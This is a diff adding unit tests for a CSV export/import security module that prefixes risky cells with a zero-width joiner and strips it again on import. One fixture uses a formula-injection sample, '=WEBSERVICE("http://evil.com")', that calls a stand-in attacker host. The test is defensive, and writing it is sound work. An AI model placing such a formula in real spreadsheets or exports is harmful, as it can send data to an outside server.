@@ -1,8 +1,12 @@
+import { generateCsv } from '@/object-record/record-index/export/hooks/useRecordIndexExportRecords';
 import { CSV_DANGEROUS_CHARACTERS } from '@/spreadsheet-import/constants/CsvDangerousCharacters';
 import { CSV_INJECTION_PREVENTION_ZWJ } from '@/spreadsheet-import/constants/CsvInjectionPreventionZwj';
 import { cleanZWJFromImportedValue } from '@/spreadsheet-import/utils/cleanZWJFromImportedValue';
 import { containsCSVProtectionZWJ } from '@/spreadsheet-import/utils/containsCSVProtectionZWJ';
+import { mapWorkbook } from '@/spreadsheet-import/utils/mapWorkbook';
 import { sanitizeValueForCSVExport } from '@/spreadsheet-import/utils/sanitizeValueForCSVExport';
+import { read } from 'xlsx-ugnis';
+import { FieldMetadataType } from '~/generated-metadata/graphql';
 
 describe('csvSecurity', () => {
   describe('CSV_DANGEROUS_CHARACTERS regex', () => {
@@ -134,6 +138,31 @@ describe('csvSecurity', () => {
     it('should handle empty strings', () => {
       expect(cleanZWJFromImportedValue('')).toBe('');
       expect(cleanZWJFromImportedValue(CSV_INJECTION_PREVENTION_ZWJ)).toBe('');
+    });
+
+    it('should strip all leading ZWJ characters, not just the first', () => {
+      const doubleZwj = `${CSV_INJECTION_PREVENTION_ZWJ}${CSV_INJECTION_PREVENTION_ZWJ}=formula`;
+      expect(cleanZWJFromImportedValue(doubleZwj)).toBe('=formula');
+
+      const tripleZwj = `${CSV_INJECTION_PREVENTION_ZWJ}${CSV_INJECTION_PREVENTION_ZWJ}${CSV_INJECTION_PREVENTION_ZWJ}+1234`;
+      expect(cleanZWJFromImportedValue(tripleZwj)).toBe('+1234');
+    });
+
+    it('should preserve ZWJ characters that appear after the leading position', () => {
+      const familyEmoji = '👨‍👩‍👧‍👦';
+      expect(cleanZWJFromImportedValue(familyEmoji)).toBe(familyEmoji);
+
+      const textWithMiddleZwj = `hello${CSV_INJECTION_PREVENTION_ZWJ}world`;
+      expect(cleanZWJFromImportedValue(textWithMiddleZwj)).toBe(
+        `hello${CSV_INJECTION_PREVENTION_ZWJ}world`,
+      );
+    });
+
+    it('should strip leading ZWJ but preserve ZWJ elsewhere in the string', () => {
+      const value = `${CSV_INJECTION_PREVENTION_ZWJ}hello${CSV_INJECTION_PREVENTION_ZWJ}world`;
+      expect(cleanZWJFromImportedValue(value)).toBe(
+        `hello${CSV_INJECTION_PREVENTION_ZWJ}world`,
+      );
     });
   });
 
@@ -386,6 +415,176 @@ describe('csvSecurity', () => {
         ['こんにちは', '你好', 'مرحبا'],
         ['+81-3-1234-5678', '北京市', 'الرياض'],
       ]);
+    });
+  });
+
+  describe('full export-to-import roundtrip via CSV file', () => {
+    const buildColumns = (
+      fields: { name: string; label: string }[],
+    ) =>
+      fields.map(({ name, label }) => ({
+        label,
+        size: 100,
+        type: FieldMetadataType.TEXT,
+        metadata: { fieldName: name },
+      }));
+
+    it('should restore plain text values unchanged after export and re-import', () => {
+      const columns = buildColumns([
+        { name: 'name', label: 'Name' },
+        { name: 'email', label: 'Email' },
+      ]);
+      const rows = [
+        { id: '1', name: 'John Doe', email: 'john@example.com' },
+        { id: '2', name: 'Jane Smith', email: 'jane@example.com' },
+      ];
+
+      const csvContent = generateCsv({ columns, rows });
+      const csvBuffer = Buffer.from(csvContent, 'utf-8');
+      const workbook = read(csvBuffer, { type: 'buffer', raw: true });
+      const importedData = mapWorkbook(workbook);
+
+      // Header row
+      expect(importedData[0]).toEqual(['Id', 'Name', 'Email']);
+      // Data rows — plain text must be identical to original
+      expect(importedData[1]).toEqual(['1', 'John Doe', 'john@example.com']);
+      expect(importedData[2]).toEqual(['2', 'Jane Smith', 'jane@example.com']);
+    });
+
+    it('should restore phone numbers starting with + after export and re-import', () => {
+      const columns = buildColumns([
+        { name: 'name', label: 'Name' },
+        { name: 'phone', label: 'Phone' },
+      ]);
+      const rows = [
+        { id: '1', name: 'Alice', phone: '+1-555-123-4567' },
+        { id: '2', name: 'Bob', phone: '+86-10-1234-5678' },
+        { id: '3', name: 'Carol', phone: '+33 1 23 45 67 89' },
+      ];
+
+      const csvContent = generateCsv({ columns, rows });
+
+      // Verify ZWJ was added during export (protection is in place)
+      expect(csvContent).toContain(CSV_INJECTION_PREVENTION_ZWJ);
+
+      const csvBuffer = Buffer.from(csvContent, 'utf-8');
+      const workbook = read(csvBuffer, { type: 'buffer', raw: true });
+      const importedData = mapWorkbook(workbook);
+
+      // Phone numbers must be restored exactly
+      expect(importedData[1]).toEqual(['1', 'Alice', '+1-555-123-4567']);
+      expect(importedData[2]).toEqual(['2', 'Bob', '+86-10-1234-5678']);
+      expect(importedData[3]).toEqual(['3', 'Carol', '+33 1 23 45 67 89']);
+    });
+
+    it('should restore formula-like values starting with = after export and re-import', () => {
+      const columns = buildColumns([
+        { name: 'name', label: 'Name' },
+        { name: 'note', label: 'Note' },
+      ]);
+      const rows = [
+        { id: '1', name: 'Test', note: '=SUM(1,2)' },
+        { id: '2', name: 'Test2', note: '@mention someone' },
+        { id: '3', name: 'Test3', note: '-$500 adjustment' },
+      ];
+
+      const csvContent = generateCsv({ columns, rows });
+
+      // Verify ZWJ was added during export
+      expect(csvContent).toContain(CSV_INJECTION_PREVENTION_ZWJ);
+
+      const csvBuffer = Buffer.from(csvContent, 'utf-8');
+      const workbook = read(csvBuffer, { type: 'buffer', raw: true });
+      const importedData = mapWorkbook(workbook);
+
+      // Formula-like values must be restored exactly
+      expect(importedData[1]).toEqual(['1', 'Test', '=SUM(1,2)']);
+      expect(importedData[2]).toEqual(['2', 'Test2', '@mention someone']);
+      expect(importedData[3]).toEqual(['3', 'Test3', '-$500 adjustment']);
+    });
+
+    it('should restore a mix of plain text, phone numbers, and formula-like values', () => {
+      const columns = buildColumns([
+        { name: 'name', label: 'Name' },
+        { name: 'phone', label: 'Phone' },
+        { name: 'note', label: 'Note' },
+      ]);
+      const rows = [
+        {
+          id: '1',
+          name: 'Alice',
+          phone: '+1-555-123-4567',
+          note: '=formula-like',
+        },
+        {
+          id: '2',
+          name: 'Bob',
+          phone: '555-9876',
+          note: 'plain note',
+        },
+        {
+          id: '3',
+          name: 'Carol',
+          phone: '+86-10-1234-5678',
+          note: '@team lead',
+        },
+      ];
+
+      const csvContent = generateCsv({ columns, rows });
+      const csvBuffer = Buffer.from(csvContent, 'utf-8');
+      const workbook = read(csvBuffer, { type: 'buffer', raw: true });
+      const importedData = mapWorkbook(workbook);
+
+      expect(importedData[1]).toEqual([
+        '1',
+        'Alice',
+        '+1-555-123-4567',
+        '=formula-like',
+      ]);
+      expect(importedData[2]).toEqual([
+        '2',
+        'Bob',
+        '555-9876',
+        'plain note',
+      ]);
+      expect(importedData[3]).toEqual([
+        '3',
+        'Carol',
+        '+86-10-1234-5678',
+        '@team lead',
+      ]);
+    });
+
+    it('should not leave any ZWJ protection characters in imported data', () => {
+      const columns = buildColumns([
+        { name: 'formula', label: 'Formula' },
+        { name: 'phone', label: 'Phone' },
+        { name: 'ref', label: 'Ref' },
+        { name: 'neg', label: 'Neg' },
+      ]);
+      const rows = [
+        {
+          id: '1',
+          formula: '=WEBSERVICE("http://evil.com")',
+          phone: '+1-555-123-4567',
+          ref: '@SUM(1,1)',
+          neg: '-$5,000',
+        },
+      ];
+
+      const csvContent = generateCsv({ columns, rows });
+      const csvBuffer = Buffer.from(csvContent, 'utf-8');
+      const workbook = read(csvBuffer, { type: 'buffer', raw: true });
+      const importedData = mapWorkbook(workbook);
+
+      // Verify no ZWJ remains in any cell of the data rows
+      for (let rowIndex = 1; rowIndex < importedData.length; rowIndex++) {
+        for (const cell of importedData[rowIndex]) {
+          if (typeof cell === 'string') {
+            expect(containsCSVProtectionZWJ(cell)).toBe(false);
+          }
+        }
+      }
     });
   });
 });
